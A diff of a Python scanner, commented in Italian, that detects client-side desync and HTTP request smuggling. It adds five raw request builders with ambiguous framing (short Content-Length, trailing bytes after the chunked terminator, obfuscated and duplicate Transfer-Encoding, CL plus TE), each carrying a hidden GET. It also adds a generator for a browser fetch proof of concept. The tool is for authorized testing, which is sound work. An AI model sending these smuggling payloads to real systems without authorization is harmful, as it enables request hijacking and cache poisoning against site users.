@@ -1,12 +1,25 @@
 #!/usr/bin/env python3
 """
-Client-Side Desynchronization (CSD) Vulnerability Detection Script — v2
+Client-Side Desynchronization (CSD) Vulnerability Detection Script — v3
 =========================================================================
 
 Rilevamento di vulnerabilità di Client-Side Desync (CSD) secondo la
 metodologia pubblicata da PortSwigger:
   - https://portswigger.net/web-security/request-smuggling/browser/client-side-desync
   - https://portswigger.net/research/browser-powered-desync-attacks
+
+Ogni endpoint viene testato con più "varianti" di framing ambiguo della
+richiesta (vedi DESYNC_VARIANTS più sotto): Content-Length dichiarato più
+corto del reale, Transfer-Encoding con coda extra dopo il chunk
+terminatore, Transfer-Encoding offuscato/duplicato (per vedere se un
+parser lo ignora cadendo su un body di lunghezza 0), e Content-Length +
+Transfer-Encoding dichiarati insieme (violazione RFC 7230 che front-end e
+back-end possono interpretare in modo diverso). Nota: solo la variante
+"cl_short" è realisticamente innescabile da un vero browser via fetch/XHR,
+perché le altre richiedono header (Transfer-Encoding, Content-Length)
+che un browser non permette a JavaScript di impostare direttamente: le
+altre varianti servono a individuare punti di ambiguità nel parsing HTTP
+della catena front-end/back-end, propedeutici a un CSD reale.
 
 SOLO per test di bug bounty / pentest autorizzati sui propri target.
 
@@ -27,6 +40,7 @@ import sys
 import time
 from concurrent.futures import ThreadPoolExecutor, as_completed
 from dataclasses import asdict, dataclass
+from typing import Callable
 from datetime import datetime, timezone
 from html.parser import HTMLParser
 from urllib.parse import urljoin, urlparse
@@ -83,6 +97,18 @@ class ProbeResult:
     details: str | None = None
     reason: str | None = None
     confidence: float | None = None
+    variant: str | None = None
+    # True quando l'esito non è un vero "non vulnerabile" ma un timeout/errore
+    # di rete durante il probe: va escluso dal calcolo della confidenza nelle
+    # conferme ripetute, altrimenti il rumore di rete abbassa la confidenza
+    # tanto quanto un vero esito negativo.
+    inconclusive: bool = False
+    # Esito del controllo di ri-sincronizzazione della coda dopo un leak
+    # confermato: True se una seconda richiesta di follow-up torna "in pari"
+    # (prova che si è trattato di uno slittamento di una posizione nella
+    # coda e non di un errore casuale), None se non è stato possibile
+    # verificarlo (es. per timeout).
+    queue_resynced: bool | None = None
 
 
 @dataclass
@@ -127,6 +153,14 @@ class RawHTTPClient:
         self.verify_tls = verify_tls
         self.sni_host = sni_host or host
         self.sock: socket.socket | ssl.SSLSocket | None = None
+        # Buffer persistente tra una read_response() e la successiva sulla
+        # stessa connessione: un singolo recv() può contenere più di una
+        # risposta (tipico su connessioni locali/veloci o quando il server
+        # risponde subito a richieste pipelined). Senza questo buffer, i
+        # byte della risposta successiva già arrivati verrebbero scartati
+        # alla fine della read_response() corrente, producendo falsi
+        # negativi proprio nei casi di desync che lo script deve rilevare.
+        self._buf = b""
 
     def connect(self) -> None:
         raw_sock = socket.create_connection((self.host, self.port), timeout=self.timeout)
@@ -139,6 +173,7 @@ class RawHTTPClient:
         else:
             self.sock = raw_sock
         self.sock.settimeout(self.timeout)
+        self._buf = b""
 
     def close(self) -> None:
         if self.sock is not None:
@@ -159,95 +194,133 @@ class RawHTTPClient:
         except socket.timeout:
             return b""
 
-    def read_response(self) -> HTTPResponse:
-        """Legge una singola risposta HTTP, rispettando Content-Length /
-        Transfer-Encoding: chunked, così da fermarsi esattamente dove finisce
-        la risposta (eventuali byte successivi restano nel socket per la
-        richiesta seguente sulla stessa connessione). Parser volutamente
-        minimale: non gestisce trailer o casi limite esotici, ma è
-        sufficiente per i server tipicamente incontrati in un test."""
-        buf = b""
-        while b"\r\n\r\n" not in buf:
+    def _read_until(self, marker: bytes) -> bytes | None:
+        """Legge dal buffer interno (riempiendolo dal socket se necessario)
+        finché `marker` non compare, poi ritorna tutto ciò che lo precede e
+        lascia il resto (incluso ciò che segue il marker) nel buffer interno
+        per la prossima chiamata — su questa o sulla prossima read_response().
+        Ritorna None se la connessione si chiude prima che il marker compaia."""
+        while marker not in self._buf:
+            chunk = self._recv_chunk()
+            if not chunk:
+                return None
+            self._buf += chunk
+        head, _, rest = self._buf.partition(marker)
+        self._buf = rest
+        return head
+
+    def _read_exact(self, n: int) -> bytes:
+        """Legge esattamente `n` byte (o meno, se la connessione si chiude
+        prima), lasciando l'eventuale eccedenza nel buffer interno."""
+        while len(self._buf) < n:
             chunk = self._recv_chunk()
             if not chunk:
                 break
-            buf += chunk
-        if b"\r\n\r\n" not in buf:
-            raise ConnectionError("connessione chiusa prima della fine degli header")
+            self._buf += chunk
+        data, self._buf = self._buf[:n], self._buf[n:]
+        return data
 
-        head, _, rest = buf.partition(b"\r\n\r\n")
-        lines = head.split(b"\r\n")
-        status_line = lines[0].decode("latin1", "replace")
-        headers: dict[str, str] = {}
-        for line in lines[1:]:
-            if b":" in line:
-                k, _, v = line.partition(b":")
-                headers[k.strip().decode("latin1").lower()] = v.strip().decode("latin1")
+    def _read_until_close(self) -> bytes:
+        """Legge finché il server non chiude la connessione: usato per i
+        body delimitati dalla chiusura (nessun Content-Length/Transfer-
+        Encoding, 'Connection: close' dichiarato)."""
+        body = self._buf
+        self._buf = b""
+        while True:
+            chunk = self._recv_chunk()
+            if not chunk:
+                return body
+            body += chunk
 
-        body = rest
+    def read_response(self) -> HTTPResponse:
+        """Legge una singola risposta HTTP, rispettando Content-Length /
+        Transfer-Encoding: chunked, così da fermarsi esattamente dove finisce
+        la risposta. Gestisce anche: risposte 1xx informazionali intermedie
+        (scartate, si continua sulla stessa connessione), body delimitato
+        dalla chiusura della connessione quando non c'è CL né TE, e segnala
+        (via log) quando CL e TE compaiono insieme nella risposta — framing
+        ambiguo anche lato risposta, non solo lato richiesta. Parser
+        volutamente minimale: non valida ogni caso limite della RFC, ma è
+        sufficiente per i server tipicamente incontrati in un test. Il
+        buffer interno è persistente tra chiamate: eventuali byte di una
+        risposta successiva già arrivati nello stesso recv() non vengono
+        scartati."""
+        while True:
+            head = self._read_until(b"\r\n\r\n")
+            if head is None:
+                raise ConnectionError("connessione chiusa prima della fine degli header")
+
+            lines = head.split(b"\r\n")
+            status_line = lines[0].decode("latin1", "replace")
+            headers: dict[str, str] = {}
+            for line in lines[1:]:
+                if b":" in line:
+                    k, _, v = line.partition(b":")
+                    headers[k.strip().decode("latin1").lower()] = v.strip().decode("latin1")
+
+            try:
+                status_code = int(status_line.split(" ")[1])
+            except (IndexError, ValueError):
+                status_code = 0
+
+            if 100 <= status_code < 200 and status_code != 101:
+                # Risposta provvisoria (es. 100 Continue, 103 Early Hints):
+                # non ha body, si continua a leggere la risposta finale
+                # vera e propria sulla stessa connessione. 101 (Switching
+                # Protocols) è escluso perché cambia protocollo e non va
+                # trattato come "scartabile".
+                logger.debug("risposta provvisoria %s ricevuta, continuo a leggere", status_code)
+                continue
+            break
+
         content_length = headers.get("content-length")
-        chunked = "chunked" in headers.get("transfer-encoding", "").lower()
+        transfer_encoding = headers.get("transfer-encoding", "")
+        chunked = "chunked" in transfer_encoding.lower()
+
+        if chunked and content_length is not None:
+            logger.debug(
+                "risposta (status %s) con Content-Length e Transfer-Encoding "
+                "insieme: framing ambiguo anche lato risposta, priorità a "
+                "chunked per RFC 7230 §3.3.3", status_code,
+            )
 
         if chunked:
-            body = self._read_chunked(body)
+            body = self._read_chunked()
         elif content_length is not None and content_length.strip().isdigit():
-            declared = int(content_length)
-            need = declared - len(body)
-            while need > 0:
-                chunk = self._recv_chunk()
-                if not chunk:
-                    break
-                body += chunk
-                need -= len(chunk)
-            body = body[:declared]
-
-        try:
-            status_code = int(status_line.split(" ")[1])
-        except (IndexError, ValueError):
-            status_code = 0
+            body = self._read_exact(int(content_length))
+        elif headers.get("connection", "").lower() == "close":
+            body = self._read_until_close()
+        else:
+            # Nessun Content-Length né Transfer-Encoding, e la connessione
+            # non è dichiarata "close": non c'è un modo affidabile di sapere
+            # dove finisce il body senza rischiare di bloccarsi in attesa di
+            # byte che non arriveranno mai. Si assume body vuoto (il caso
+            # comune per 204/304 e molte risposte minimali) — un'ambiguità
+            # di per sé degna di nota, ma non trattata come fatale.
+            body = b""
 
         return HTTPResponse(status_code, status_line, headers, body)
 
-    def _read_chunked(self, already_read: bytes) -> bytes:
-        buf = already_read
+    def _read_chunked(self) -> bytes:
         body = b""
         while True:
-            while b"\r\n" not in buf:
-                chunk = self._recv_chunk()
-                if not chunk:
-                    return body
-                buf += chunk
-            size_line, _, buf = buf.partition(b"\r\n")
+            size_line = self._read_until(b"\r\n")
+            if size_line is None:
+                return body
             try:
                 size = int(size_line.split(b";")[0], 16)
             except ValueError:
                 return body
             if size == 0:
+                # Consuma gli eventuali trailer, riga per riga, fino alla
+                # riga vuota che chiude il body chunked (RFC 7230 §4.1.2).
+                while True:
+                    trailer_line = self._read_until(b"\r\n")
+                    if trailer_line is None or trailer_line == b"":
+                        break
                 return body
-            while len(buf) < size + 2:
-                chunk = self._recv_chunk()
-                if not chunk:
-                    return body
-                buf += chunk
-            body += buf[:size]
-            buf = buf[size + 2:]
-
-
-def build_post_with_hidden_tail(path: str, host: str, visible_body: bytes,
-                                 hidden_tail: bytes) -> bytes:
-    """Costruisce una POST il cui Content-Length dichiara solo `visible_body`,
-    ma sul filo include anche `hidden_tail` subito dopo. Vedi il docstring del
-    modulo per la spiegazione della tecnica."""
-    headers = {
-        "Host": host,
-        "User-Agent": USER_AGENT,
-        "Content-Type": "application/x-www-form-urlencoded",
-        "Content-Length": str(len(visible_body)),
-        "Connection": "keep-alive",
-    }
-    header_block = "".join(f"{k}: {v}\r\n" for k, v in headers.items())
-    request_line = f"POST {path} HTTP/1.1\r\n"
-    return request_line.encode() + header_block.encode() + b"\r\n" + visible_body + hidden_tail
+            body += self._read_exact(size)
+            self._read_exact(2)  # CRLF finale del chunk
 
 
 def build_simple_get(path: str, host: str) -> bytes:
@@ -257,6 +330,171 @@ def build_simple_get(path: str, host: str) -> bytes:
         f"User-Agent: {USER_AGENT}\r\n"
         f"Connection: keep-alive\r\n\r\n"
     ).encode()
+
+
+def _hidden_request(host: str, test_id: str) -> bytes:
+    """La richiesta 'nascosta' che, se il desync avviene, viene letta dal
+    server come richiesta successiva sulla stessa connessione invece che
+    come parte del body della richiesta precedente."""
+    return (
+        f"GET /404-csd-{test_id} HTTP/1.1\r\n"
+        f"Host: {host}\r\nFoo: bar\r\n\r\n"
+    ).encode()
+
+
+def _chunked_body(data: bytes) -> bytes:
+    return f"{len(data):x}\r\n".encode() + data + b"\r\n0\r\n\r\n"
+
+
+# --------------------------------------------------------------------------- #
+# Varianti di framing ambiguo (CL short, TE con coda extra, TE offuscato/
+# duplicato, CL+TE insieme). Ogni builder riceve (path, host, test_id) e
+# ritorna i byte grezzi della richiesta, con la "hidden request" incorporata
+# in un punto che, in caso di desync, finisce interpretata come richiesta
+# successiva sulla stessa connessione keep-alive.
+# --------------------------------------------------------------------------- #
+
+def build_variant_cl_short(path: str, host: str, test_id: str) -> bytes:
+    """CL.0 classico: Content-Length dichiara solo `visible_body`, ma sul
+    filo viene inviata anche la hidden request subito dopo."""
+    visible_body = b"test=1"
+    headers = {
+        "Host": host,
+        "User-Agent": USER_AGENT,
+        "Content-Type": "application/x-www-form-urlencoded",
+        "Content-Length": str(len(visible_body)),
+        "Connection": "keep-alive",
+    }
+    header_block = "".join(f"{k}: {v}\r\n" for k, v in headers.items())
+    request_line = f"POST {path} HTTP/1.1\r\n"
+    return (request_line.encode() + header_block.encode() + b"\r\n"
+            + visible_body + _hidden_request(host, test_id))
+
+
+def build_variant_te_extra_after_terminator(path: str, host: str, test_id: str) -> bytes:
+    """TE chunked correttamente formato, ma con byte extra (la hidden
+    request) subito dopo il chunk terminatore '0\\r\\n\\r\\n'. Su un server
+    che non delimita rigorosamente la fine del body chunked, quei byte
+    possono finire mescolati alla richiesta successiva invece di essere
+    scartati o bufferizzati come nuova richiesta pulita."""
+    chunked_body = _chunked_body(b"test=1")
+    headers = {
+        "Host": host,
+        "User-Agent": USER_AGENT,
+        "Content-Type": "application/x-www-form-urlencoded",
+        "Transfer-Encoding": "chunked",
+        "Connection": "keep-alive",
+    }
+    header_block = "".join(f"{k}: {v}\r\n" for k, v in headers.items())
+    request_line = f"POST {path} HTTP/1.1\r\n"
+    return (request_line.encode() + header_block.encode() + b"\r\n"
+            + chunked_body + _hidden_request(host, test_id))
+
+
+def build_variant_te_space_before_colon(path: str, host: str, test_id: str) -> bytes:
+    """Transfer-Encoding con uno spazio prima dei due punti ('Transfer-Encoding :
+    chunked'): header non valido per RFC 7230, che alcuni parser ignorano
+    del tutto. Se il server che riceve la richiesta non riconosce questo
+    header come un vero Transfer-Encoding e non c'è Content-Length, deve
+    considerare il body di lunghezza zero: i byte della hidden request
+    inviati subito dopo gli header diventano allora la richiesta
+    successiva sulla connessione."""
+    header_lines = (
+        f"Host: {host}\r\n"
+        f"User-Agent: {USER_AGENT}\r\n"
+        f"Content-Type: application/x-www-form-urlencoded\r\n"
+        f"Transfer-Encoding : chunked\r\n"
+        f"Connection: keep-alive\r\n"
+    )
+    request_line = f"POST {path} HTTP/1.1\r\n"
+    return request_line.encode() + header_lines.encode() + b"\r\n" + _hidden_request(host, test_id)
+
+
+def build_variant_te_duplicate(path: str, host: str, test_id: str) -> bytes:
+    """Due header Transfer-Encoding (chunked, poi identity): RFC 7230
+    impone di rifiutare la richiesta; se invece viene accettata usando
+    l'ultimo valore ('identity'), il server tratta il body come assente e
+    i byte della hidden request diventano la richiesta successiva."""
+    header_lines = (
+        f"Host: {host}\r\n"
+        f"User-Agent: {USER_AGENT}\r\n"
+        f"Content-Type: application/x-www-form-urlencoded\r\n"
+        f"Transfer-Encoding: chunked\r\n"
+        f"Transfer-Encoding: identity\r\n"
+        f"Connection: keep-alive\r\n"
+    )
+    request_line = f"POST {path} HTTP/1.1\r\n"
+    return request_line.encode() + header_lines.encode() + b"\r\n" + _hidden_request(host, test_id)
+
+
+def build_variant_cl_te_both(path: str, host: str, test_id: str) -> bytes:
+    """Content-Length e Transfer-Encoding dichiarati insieme nella stessa
+    richiesta: per RFC 7230 §3.3.3 va rifiutata (ambiguità tra front-end e
+    back-end su quale dei due usare per delimitare il body). Qui il body è
+    comunque un chunked valido seguito dalla hidden request: se un layer
+    della catena usa il Content-Length (che copre solo il primo chunk) e
+    un altro usa il framing chunked, il punto in cui finisce la richiesta
+    diventa ambiguo."""
+    chunk_data = b"test=1"
+    chunked_body = _chunked_body(chunk_data)
+    header_lines = (
+        f"Host: {host}\r\n"
+        f"User-Agent: {USER_AGENT}\r\n"
+        f"Content-Type: application/x-www-form-urlencoded\r\n"
+        f"Content-Length: {len(chunk_data)}\r\n"
+        f"Transfer-Encoding: chunked\r\n"
+        f"Connection: keep-alive\r\n"
+    )
+    request_line = f"POST {path} HTTP/1.1\r\n"
+    return (request_line.encode() + header_lines.encode() + b"\r\n"
+            + chunked_body + _hidden_request(host, test_id))
+
+
+@dataclass
+class DesyncVariant:
+    name: str
+    description: str
+    builder: "Callable[[str, str, str], bytes]"
+    # True solo se la variante è realisticamente innescabile da un browser
+    # reale (fetch/XHR) senza dover impostare header "forbidden".
+    browser_exploitable: bool = False
+    # True se, indipendentemente dal leak della hidden request, anche il
+    # solo status della prima risposta (non un errore 4xx di rifiuto) è
+    # già un indicatore di ambiguità RFC da segnalare.
+    flag_non_rejection: bool = False
+
+
+DESYNC_VARIANTS: list[DesyncVariant] = [
+    DesyncVariant(
+        "cl_short",
+        "Content-Length dichiarato più corto del body reale (CL.0)",
+        build_variant_cl_short,
+        browser_exploitable=True,
+    ),
+    DesyncVariant(
+        "te_extra_after_terminator",
+        "Transfer-Encoding chunked con byte extra dopo il terminatore",
+        build_variant_te_extra_after_terminator,
+    ),
+    DesyncVariant(
+        "te_space_before_colon",
+        "Transfer-Encoding offuscato (spazio prima dei due punti)",
+        build_variant_te_space_before_colon,
+    ),
+    DesyncVariant(
+        "te_duplicate",
+        "Due header Transfer-Encoding (chunked + identity)",
+        build_variant_te_duplicate,
+    ),
+    DesyncVariant(
+        "cl_te_both",
+        "Content-Length e Transfer-Encoding dichiarati insieme",
+        build_variant_cl_te_both,
+        flag_non_rejection=True,
+    ),
+]
+
+VARIANTS_BY_NAME: dict[str, DesyncVariant] = {v.name: v for v in DESYNC_VARIANTS}
 
 
 # --------------------------------------------------------------------------- #
@@ -441,41 +679,47 @@ class DesyncProbe:
         return RawHTTPClient(self.host, self.port, self.use_tls,
                               timeout=self.timeout, verify_tls=self.verify_tls)
 
-    def probe(self, endpoint: str) -> ProbeResult:
-        """Invia una richiesta con Content-Length dichiarato più corto dei
-        byte realmente trasmessi (il resto è una richiesta GET "nascosta" con
-        un identificativo univoco), poi una richiesta di follow-up sulla
-        stessa connessione: se la risposta che arriva per prima è quella
-        della richiesta nascosta invece che quella del follow-up, è il
-        segnale di desync."""
+    def probe_variant(self, endpoint: str, variant: DesyncVariant) -> ProbeResult:
+        """Invia una richiesta costruita secondo `variant` (un particolare
+        framing ambiguo: vedi DESYNC_VARIANTS), che incorpora una richiesta
+        GET "nascosta" con un identificativo univoco, poi una richiesta di
+        follow-up sulla stessa connessione: se la risposta che arriva per
+        prima è quella della richiesta nascosta invece che quella del
+        follow-up, è il segnale di desync."""
         path = self.full_path(endpoint)
         test_id = random_id(12)
-        visible_body = b"test=1"
-        hidden_tail = (
-            f"GET /404-csd-{test_id} HTTP/1.1\r\n"
-            f"Host: {self.host}\r\nFoo: bar\r\n\r\n"
-        ).encode()
+        tag = f"[{variant.name}]"
 
         client = self._client()
         try:
             client.connect()
-            request = build_post_with_hidden_tail(path, self.host, visible_body, hidden_tail)
+            request = variant.builder(path, self.host, test_id)
             start = time.monotonic()
             client.send_raw(request)
             try:
                 response1 = client.read_response()
-            except (socket.timeout, ConnectionError, OSError):
+            except (socket.timeout, ConnectionError, OSError) as exc:
                 return ProbeResult(
-                    endpoint,
-                    reason="timeout: il server ha atteso i byte residui dichiarati "
-                    "nel Content-Length (non vulnerabile)",
+                    endpoint, variant=variant.name, inconclusive=True,
+                    reason=f"{tag} timeout/errore di rete ({exc}) - esito "
+                    "inconcludente, non un vero negativo",
                 )
             elapsed = time.monotonic() - start
 
+            non_rejection_note = ""
+            if variant.flag_non_rejection and response1.status_code not in (400, 413, 501):
+                non_rejection_note = (
+                    " — il server ha accettato Content-Length e Transfer-Encoding "
+                    "insieme (violazione RFC 7230 §3.3.3): front-end e back-end "
+                    "potrebbero disaccordare su quale usare per delimitare il body"
+                )
+
             if elapsed >= 2.0:
                 return ProbeResult(
-                    endpoint, response_time=elapsed, status1=response1.status_code,
-                    reason=f"il server ha impiegato {elapsed:.2f}s - non vulnerabile",
+                    endpoint, variant=variant.name, response_time=elapsed,
+                    status1=response1.status_code,
+                    reason=f"{tag} il server ha impiegato {elapsed:.2f}s - "
+                    f"non vulnerabile{non_rejection_note}",
                 )
 
             time.sleep(0.5)
@@ -484,29 +728,68 @@ class DesyncProbe:
                 response2 = client.read_response()
             except (socket.timeout, ConnectionError, OSError):
                 return ProbeResult(
-                    endpoint, potential=True, response_time=elapsed,
-                    status1=response1.status_code,
-                    reason="la richiesta di follow-up è andata in timeout - "
-                    "desync possibile ma non confermato",
+                    endpoint, variant=variant.name, potential=True, inconclusive=True,
+                    response_time=elapsed, status1=response1.status_code,
+                    reason=f"{tag} la richiesta di follow-up è andata in timeout - "
+                    f"desync possibile ma non confermato (esito inconcludente, "
+                    f"non un vero negativo){non_rejection_note}",
                 )
 
             body_text = response2.body.decode("latin1", "replace")
             headers_text = " ".join(f"{k}: {v}" for k, v in response2.headers.items())
             if response2.status_code == 404 and (test_id in body_text or test_id in headers_text):
+                queue_resynced = self._check_queue_resync(client, path)
+                resync_note = {
+                    True: " — confermato anche da una terza richiesta tornata in pari "
+                          "(prova che si tratta di uno slittamento di una posizione nella "
+                          "coda, non di un errore casuale)",
+                    False: " — ATTENZIONE: anche una terza richiesta è risultata fuori "
+                           "sincrono: possibile coda più profonda o comportamento diverso "
+                           "dal semplice CSD, verificare manualmente",
+                    None: " (non è stato possibile verificare la ri-sincronizzazione "
+                          "della coda per timeout/errore di rete)",
+                }[queue_resynced]
                 return ProbeResult(
-                    endpoint, vulnerable=True, response_time=elapsed,
+                    endpoint, vulnerable=True, variant=variant.name, response_time=elapsed,
                     status1=response1.status_code, status2=response2.status_code,
-                    test_id=test_id,
-                    details=f"la richiesta nascosta ({test_id}) ha ricevuto risposta 404 "
-                    "sulla connessione riutilizzata, al posto del follow-up",
+                    test_id=test_id, queue_resynced=queue_resynced,
+                    details=f"{tag} la richiesta nascosta ({test_id}) ha ricevuto "
+                    f"risposta 404 sulla connessione riutilizzata, al posto del "
+                    f"follow-up{non_rejection_note}{resync_note}",
                 )
             return ProbeResult(
-                endpoint, potential=True, response_time=elapsed,
+                endpoint, variant=variant.name, potential=bool(non_rejection_note),
+                response_time=elapsed,
                 status1=response1.status_code, status2=response2.status_code,
-                reason="risposta rapida ma nessun desync confermato",
+                reason=f"{tag} risposta rapida ma nessun desync confermato{non_rejection_note}",
             )
         finally:
             client.close()
+
+    def _check_queue_resync(self, client: RawHTTPClient, path: str) -> bool | None:
+        """Dopo aver osservato il leak (la hidden request ha "rubato" la
+        risposta del follow-up), invia UNA richiesta in più sulla stessa
+        connessione e verifica che torni la risposta attesa per `path`
+        (non più un 404 con contenuti della hidden request). Se la coda
+        torna in pari dopo esattamente uno slittamento, è una prova più
+        solida che il leak era davvero uno slittamento di una posizione
+        nella coda delle risposte (il meccanismo di un vero CSD) e non una
+        coincidenza o un errore del server scorrelato. Non prova ancora un
+        impatto su una vittima reale: per quello serve un test mirato (es.
+        cache poisoning) con un'altra connessione/vittima."""
+        try:
+            client.send_raw(build_simple_get(path, self.host))
+            response3 = client.read_response()
+        except (socket.timeout, ConnectionError, OSError):
+            return None
+        body_text = response3.body.decode("latin1", "replace")
+        looks_like_stale_hidden = response3.status_code == 404 and "404-csd-" in body_text
+        return not looks_like_stale_hidden
+
+    def probe(self, endpoint: str, variants: list[DesyncVariant] | None = None) -> list[ProbeResult]:
+        """Esegue tutte le varianti di desync (o il sottoinsieme passato) su
+        un endpoint e ritorna un risultato per ciascuna."""
+        return [self.probe_variant(endpoint, v) for v in (variants or DESYNC_VARIANTS)]
 
 
 # --------------------------------------------------------------------------- #
@@ -585,15 +868,16 @@ class DesyncScanner:
         with ThreadPoolExecutor(max_workers=self.concurrency) as pool:
             futures = {pool.submit(self.probe.probe, ep): ep for ep in endpoints}
             for future in as_completed(futures):
-                result = future.result()
-                if result.vulnerable:
-                    vulnerable.append(result)
-                    logger.warning("[VULNERABILE] %s - %s", result.endpoint, result.details)
-                elif result.potential:
-                    potential.append(result)
-                    logger.info("[POTENZIALE] %s - %s", result.endpoint, result.reason)
-                else:
-                    logger.debug("[OK] %s - %s", result.endpoint, result.reason)
+                results = future.result()  # una ProbeResult per variante testata
+                for result in results:
+                    if result.vulnerable:
+                        vulnerable.append(result)
+                        logger.warning("[VULNERABILE] %s - %s", result.endpoint, result.details)
+                    elif result.potential:
+                        potential.append(result)
+                        logger.info("[POTENZIALE] %s - %s", result.endpoint, result.reason)
+                    else:
+                        logger.debug("[OK] %s - %s", result.endpoint, result.reason)
                 if self.delay:
                     time.sleep(self.delay)
         return vulnerable, potential
@@ -630,23 +914,67 @@ class DesyncScanner:
         return vulnerable
 
     def confirm(self, result: ProbeResult) -> ProbeResult:
-        logger.info("Conferma vulnerabilità per %s...", result.endpoint)
+        """Ripete solo la variante che ha segnalato la vulnerabilità (non
+        tutte le varianti), per non sprecare richieste su quelle già
+        risultate non vulnerabili su questo endpoint.
+
+        La confidenza è calcolata solo sui tentativi "conclusivi": un
+        timeout o un errore di rete durante il probe (campo
+        `inconclusive`) non è un vero esito negativo, quindi va escluso dal
+        denominatore. Altrimenti il rumore di rete abbasserebbe la
+        confidenza allo stesso modo di un vero "non vulnerabile", rendendo
+        la soglia --confidence-threshold inaffidabile su target lenti o
+        instabili."""
+        logger.info("Conferma vulnerabilità per %s (variante: %s)...", result.endpoint, result.variant)
+        variant = VARIANTS_BY_NAME.get(result.variant) if result.variant else None
+        if variant is None:
+            variant = DESYNC_VARIANTS[0]
+            logger.debug("variante '%s' non riconosciuta, uso '%s' come fallback",
+                         result.variant, variant.name)
         confirmations = 0
+        inconclusive = 0
         for i in range(self.confirmations):
             logger.debug("conferma %d/%d", i + 1, self.confirmations)
-            if self.probe.probe(result.endpoint).vulnerable:
+            attempt = self.probe.probe_variant(result.endpoint, variant)
+            if attempt.vulnerable:
                 confirmations += 1
+            elif attempt.inconclusive:
+                inconclusive += 1
             time.sleep(1)
-        confidence = (confirmations / self.confirmations) * 100
+        conclusive_attempts = self.confirmations - inconclusive
+        confidence = (confirmations / conclusive_attempts * 100) if conclusive_attempts else 0.0
         result.confidence = confidence
-        logger.info("%d/%d conferme (confidenza %.1f%%)", confirmations, self.confirmations, confidence)
+        if inconclusive:
+            result.details = (
+                f"{result.details or ''} [conferme: {confirmations}/{conclusive_attempts} "
+                f"conclusive, {inconclusive} inconcludenti per timeout/errori di rete "
+                f"escluse dal calcolo]"
+            )
+        logger.info(
+            "%d/%d conferme conclusive (confidenza %.1f%%)%s",
+            confirmations, conclusive_attempts, confidence,
+            f" — {inconclusive} tentativi inconcludenti esclusi" if inconclusive else "",
+        )
         return result
 
     # -- PoC ----------------------------------------------------------------- #
 
-    def generate_browser_poc(self, endpoint: str) -> str:
+    def generate_browser_poc(self, endpoint: str, variant_name: str | None = None) -> str:
         test_id = random_id(8)
-        return f"""// Proof of concept Client-Side Desync
+        variant = VARIANTS_BY_NAME.get(variant_name) if variant_name else None
+        if variant is not None and not variant.browser_exploitable:
+            caveat = (
+                f"// NOTA: la variante confermata e' '{variant.name}' ({variant.description}),\n"
+                "// che si basa su header (Transfer-Encoding/Content-Length duplicati o\n"
+                "// malformati) che un browser NON permette a JavaScript di impostare via\n"
+                "// fetch/XHR (sono 'forbidden header name'). Questo PoC riproduce invece la\n"
+                "// variante 'cl_short', l'unica genuinamente innescabile da un browser reale:\n"
+                "// va verificato a parte se esiste un componente di rete (proxy/CDN) che\n"
+                "// genera per conto del client un framing equivalente a quello rilevato.\n"
+            )
+        else:
+            caveat = ""
+        return f"""{caveat}// Proof of concept Client-Side Desync
 // Da eseguire nella console del browser, da un'origine diversa (serve HTTPS)
 fetch('{self.target_url}{endpoint}', {{
     method: 'POST',
@@ -699,9 +1027,10 @@ fetch('{self.target_url}{endpoint}', {{
         if confirmed:
             logger.warning("Vulnerabilità Client-Side Desync CONFERMATE:")
             for v in confirmed:
-                logger.warning("  - %s (tempo di risposta %.2fs)", v.endpoint, v.response_time or 0)
+                logger.warning("  - %s [variante: %s] (tempo di risposta %.2fs)",
+                               v.endpoint, v.variant, v.response_time or 0)
             logger.info("Esempio di PoC browser per %s:\n%s", confirmed[0].endpoint,
-                        self.generate_browser_poc(confirmed[0].endpoint))
+                        self.generate_browser_poc(confirmed[0].endpoint, confirmed[0].variant))
         elif all_potential:
             logger.info("Indicatori potenziali trovati ma non confermati:")
             for p in all_potential:
